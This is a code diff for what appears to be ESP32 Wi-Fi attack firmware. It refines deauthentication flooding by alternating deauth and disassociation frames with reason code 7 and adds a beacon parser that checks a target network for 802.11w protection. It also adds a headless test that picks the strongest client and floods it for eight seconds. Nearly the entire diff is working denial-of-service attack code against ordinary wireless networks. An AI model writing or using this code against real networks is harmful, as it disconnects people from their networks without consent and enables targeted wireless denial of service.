@@ -143,6 +143,14 @@ static void buildDeauthTo(const uint8_t* bssid, const uint8_t* dst) {
   memcpy(s_deauthFrame + 16, bssid, 6);                      // addr3 = bssid
   s_deauthFrame[24] = 0x02; s_deauthFrame[25] = 0x00;        // reason: leaving
 }
+
+// Kick frame: alternate deauth (0xC0) / disassoc (0xA0), reason 0x07
+// (class-3 frame from nonassociated STA) - widely honored by Android STAs.
+static void buildKickFrame(const uint8_t* bssid, const uint8_t* dst, bool disassoc) {
+  buildDeauthTo(bssid, dst);
+  s_deauthFrame[0] = disassoc ? 0xA0 : 0xC0;
+  s_deauthFrame[24] = 0x07;
+}
 static void buildDeauth(const uint8_t* bssid) { buildDeauthTo(bssid, nullptr); }
 
 static int s_apChCur = -1;
@@ -161,31 +169,6 @@ static void wfSpamPrintf(const char* fmt, ...) {
   gfxStatus("%s", b);
 }
 
-static void wfDeauthSpam() {
-  gfxHeader("DEAUTH SPAM ALL");
-  gfxNote("scan...");
-  int n = wfScanList(true);
-  gfxRow(n > 0, "%d aps, rot long=stop", n);
-  if (n <= 0) return;
-  wfBeginBusy();
-  long sent = 0;
-  int i = 0;
-  while (wfBusy && !wfStopRequested()) {
-    ApInfo& a = s_aps[i % n];
-    wfApOnCh(a.ch);
-    buildDeauth(a.bssid);
-    for (int k = 0; k < 16 && wfBusy && !wfStopRequested(); k++) {
-      if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
-      delay(2);
-    }
-    wfSpamPrintf("AP %d/%d c%02d sent=%ld", i % n + 1, n, a.ch, sent);
-    i++;
-  }
-  wfApOff();
-  wfEndBusy();
-  logf("[deauth] rot stopped sent=%ld", sent);
-}
-
 struct StaInfo { uint8_t mac[6]; int8_t rssi; uint32_t seen; };
 static StaInfo s_stas[16];
 static int s_staN = 0;
@@ -197,10 +180,9 @@ static void IRAM_ATTR staRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   wifi_promiscuous_pkt_t* p = (wifi_promiscuous_pkt_t*)buf;
   const uint8_t* f = p->payload;
   if (p->rx_ctrl.sig_len < 26) return;
-  if (memcmp(f + 4, s_staTarget, 6) != 0) return;
-  if (type == WIFI_PKT_MGMT) { s_rxMgmt++; return; }
-  s_rxData++;
-  int i = 0;
+  if (memcmp(f + 4, s_staTarget, 6) != 0) return;   // A1 == BSSID -> uplink
+  if (type == WIFI_PKT_MGMT) s_rxMgmt++; else s_rxData++;
+  int i = 0;   // client MAC = A2 (f+10), same for data and uplink mgmt
   for (; i < s_staN; i++) if (memcmp(s_stas[i].mac, f + 10, 6) == 0) break;
   if (i == s_staN) {
     if (s_staN >= 16) return;
@@ -289,15 +271,13 @@ static void wfDeauthTarget() {
   int ncl = s_staN;
   logf("[deauth] target '%s' clients=%d", a.ssid, ncl);
   esp_wifi_set_max_tx_power(84);       // 20 dBm cap
-  buildDeauth(a.bssid);                // broadcast fallback frame
   wfBeginBusy();
   long sent = 0;
   uint32_t it = 0, statAt = millis();
   while (wfBusy && !wfStopRequested()) {
-    if (ncl > 0) {                     // unicast knockdown, rotate over clients
-      buildDeauthTo(a.bssid, s_stas[it % ncl].mac);
-      if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
-    } else if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
+    if (ncl > 0) buildKickFrame(a.bssid, s_stas[it % ncl].mac, it & 1);
+    else         buildKickFrame(a.bssid, nullptr, it & 1);   // fallback: broadcast
+    if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
     if (millis() - statAt >= 500) {
       wfSpamPrintf("sent=%ld", sent);
       statAt = millis();
@@ -571,11 +551,11 @@ static void wfDeauthTargetSta() {
          s_stas[si].mac[2], s_stas[si].mac[3], s_stas[si].mac[4], s_stas[si].mac[5]);
   gfxNote("long=stop");
   wfApOnCh(a.ch);
-  buildDeauthTo(a.bssid, s_stas[si].mac);
   wfBeginBusy();
   long sent = 0;
   uint32_t it = 0;
   while (wfBusy && !wfStopRequested()) {
+    buildKickFrame(a.bssid, s_stas[si].mac, it & 1);
     if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
     if (++it % 64 == 0) delay(1);  // yield for idle task (task WDT)
   }
@@ -824,6 +804,51 @@ static void wfFloodTest() {
   wfApOff();
 }
 
+// PMF (802.11w) probe: capture target beacon, parse MFR capable/required.
+static volatile int s_pmfCap = -1, s_pmfReq = -1, s_pmfRsn = 0, s_pmfLen = 0;
+static const uint8_t* s_pmfBssid = nullptr;
+static void IRAM_ATTR pmfBeaconCb(void* buf, wifi_promiscuous_pkt_type_t type) {
+  if (type != WIFI_PKT_MGMT) return;
+  wifi_promiscuous_pkt_t* p = (wifi_promiscuous_pkt_t*)buf;
+  const uint8_t* f = p->payload;
+  int len = p->rx_ctrl.sig_len;
+  if (len < 36) return;
+  if (memcmp(f + 16, s_pmfBssid, 6) != 0) return;   // A3 = BSSID
+  if ((f[0] & 0xFC) != 0x80) return;                 // beacon subtype
+  s_pmfCap = f[34] | (f[35] << 8);                   // capability info
+  s_pmfLen = len;
+  int o = 36;
+  while (o + 2 <= len) {
+    uint8_t tag = f[o], tlen = f[o + 1];
+    if (tag == 48) {                                 // RSN IE
+      s_pmfRsn = 1;
+      int q = o + 4;                                 // skip tag+len+version
+      if (q + 2 <= len) {
+        int pc = f[q] | (f[q + 1] << 8); q += 2 + pc * 4;   // pairwise suites
+        if (q + 2 <= len) {
+          int ac = f[q] | (f[q + 1] << 8); q += 2 + ac * 4; // AKM suites
+          if (q + 2 <= len) s_pmfReq = f[q] | (f[q + 1] << 8);
+        }
+      }
+      break;
+    }
+    o += 2 + tlen;
+  }
+}
+static void wfPmfCheck(const uint8_t* bssid) {
+  s_pmfCap = s_pmfReq = -1;
+  s_pmfRsn = 0;
+  s_pmfBssid = bssid;
+  esp_wifi_set_promiscuous_rx_cb(pmfBeaconCb);
+  esp_wifi_set_promiscuous(true);
+  uint32_t t0 = millis();
+  while (millis() - t0 < 700 && s_pmfCap < 0) delay(5);
+  esp_wifi_set_promiscuous(false);
+  logf("[dtarg] pmf cap=%04x rsn=%d rsncap=%04x mfrCap=%d mfrReq=%d len=%d",
+       s_pmfCap, s_pmfRsn, s_pmfReq, (s_pmfCap >> 10) & 1,
+       s_pmfReq >= 0 ? (s_pmfReq >> 11) & 1 : -1, s_pmfLen);
+}
+
 // Headless DEAUTH TARGET replay (serial "dtarg [ssid]"): scan, pick AP
 // (by ssid substring, else strongest), collect clients, unicast flood 8 s.
 static void wfTargetTest(const char* ssid) {
@@ -849,25 +874,36 @@ static void wfTargetTest(const char* ssid) {
     logf("[dtarg] sta%d %02X:%02X:%02X:%02X:%02X:%02X rssi%d", i,
          s_stas[i].mac[0], s_stas[i].mac[1], s_stas[i].mac[2],
          s_stas[i].mac[3], s_stas[i].mac[4], s_stas[i].mac[5], s_stas[i].rssi);
+  wfPmfCheck(a.bssid);
   esp_wifi_set_max_tx_power(84);
-  buildDeauth(a.bssid);
-  s_rxData = s_rxMgmt = 0;
   esp_wifi_set_promiscuous_rx_cb(staRxCb);
-  esp_wifi_set_promiscuous(true);   // watch phone uplink during the flood
+  esp_wifi_set_promiscuous(true);
+  // Focus the strongest client (the phone), not rotate over all.
+  int focus = -1;
+  for (int i = 0; i < s_staN; i++)
+    if (focus < 0 || s_stas[i].rssi > s_stas[focus].rssi) focus = i;
+  if (focus >= 0) logf("[dtarg] focus sta%d rssi%d", focus, s_stas[focus].rssi);
+  // BASELINE: phone uplink rate with no attack (3 s), full RX.
+  s_rxData = s_rxMgmt = 0;
+  { uint32_t t0 = millis(); while (millis() - t0 < 3000) delay(5); }
+  logf("[dtarg] baseline 3s rxData=%lu rxMgmt=%lu",
+       (unsigned long)s_rxData, (unsigned long)s_rxMgmt);
+  // FLOOD: kick frames at observable ~1k fps (8 s) so rx counters stay honest.
+  s_rxData = s_rxMgmt = 0;
   wfBeginBusy();
   long sent = 0;
   uint32_t it = 0, t0 = millis();
   while (wfBusy && !wfStopRequested() && millis() - t0 < 8000) {
-    if (s_staN > 0) {
-      buildDeauthTo(a.bssid, s_stas[it % s_staN].mac);
-      if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
-    } else if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
-    if (++it % 64 == 0) delay(1);  // full rate, yield for task WDT
+    if (focus >= 0) buildKickFrame(a.bssid, s_stas[focus].mac, it & 1);
+    else            buildKickFrame(a.bssid, nullptr, it & 1);
+    if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
+    it++;
+    delay(1);   // ~1k fps: keeps RX windows open for honest rx counters
   }
   esp_wifi_set_promiscuous(false);
   wfApOff();
   wfEndBusy();
-  logf("[dtarg] done sent=%ld rxData=%lu rxMgmt=%lu", sent,
+  logf("[dtarg] flood sent=%ld rxData=%lu rxMgmt=%lu", sent,
        (unsigned long)s_rxData, (unsigned long)s_rxMgmt);
 }
 
